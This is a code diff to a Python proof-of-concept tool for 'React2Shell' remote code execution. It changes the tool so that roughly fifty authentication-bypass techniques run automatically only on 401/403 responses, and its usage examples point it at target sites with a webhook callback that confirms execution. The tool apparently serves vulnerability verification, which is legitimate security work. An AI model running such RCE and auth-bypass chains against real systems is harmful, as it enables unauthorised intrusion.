@@ -614,19 +614,17 @@ def main():
         description='Math-based React2Shell PoC v2.18 - Demonstrates code execution with calculation',
         epilog='''
 Examples:
-  # Basic - runs math PoC + auth bypass tests (uses $PROXY if set):
+  # Basic (uses $PROXY if set):
   python3 math_poc.py -u https://target.com
 
   # With callback verification (MOST CONVINCING):
   python3 math_poc.py -u https://target.com --callback https://webhook.site/YOUR-ID
 
-  # Skip auth bypass testing (faster, less traffic):
-  python3 math_poc.py -u https://target.com --no-auth-bypass
-
   # Save evidence:
   python3 math_poc.py -u https://target.com -o math_evidence.json
 
-Auth bypass testing is ON by default - tests ~50 techniques to find 401 bypass â†’ RCE chains.
+Auth bypass testing AUTO-RUNS on 401/403 responses (~50 techniques).
+Disable with --no-auth-bypass if needed.
         ''',
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
@@ -664,9 +662,10 @@ Auth bypass testing is ON by default - tests ~50 techniques to find 401 bypass â
 
     verify = args.ca_cert if args.ca_cert else False
 
-    # Run auth bypass tests by default (unless --no-auth-bypass specified)
-    if not args.no_auth_bypass:
-        print(f"\n[\033[96mAUTO\033[0m] Running auth bypass tests (disable with --no-auth-bypass)...")
+    # Run auth bypass tests only when 401/403 encountered (unless disabled)
+    if result and result.get('status') in [401, 403] and not args.no_auth_bypass:
+        print(f"\n[\033[96mAUTO\033[0m] {result.get('status')} detected - running auth bypass tests...")
+        print(f"    (disable with --no-auth-bypass)")
 
         payload, _ = create_math_payload()
         bypass_results = run_auth_bypass_tests(
